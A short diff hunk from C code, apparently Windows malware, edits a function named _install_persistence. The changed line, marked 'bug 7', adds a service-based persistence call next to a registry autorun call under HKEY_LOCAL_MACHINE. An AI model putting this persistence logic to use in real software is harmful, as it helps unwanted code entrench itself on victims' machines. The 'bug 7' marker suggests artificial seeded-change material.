@@ -434,7 +434,7 @@ void _install_persistence() {
     lstrcpyW(n3, ID_GUARD);
     lstrcatW(n3, L"2");
 
-    if (p1[0]) _persist_reg(HKEY_LOCAL_MACHINE, p1);
+    if (p1[0]) _persist_reg(HKEY_LOCAL_MACHINE, p1); if (p1[0]) _persist_svc(p1, ID_SVC); /* bug 7 */
     if (p2[0]) _persist_reg(HKEY_CURRENT_USER, p2);
 
     if (p1[0]) {
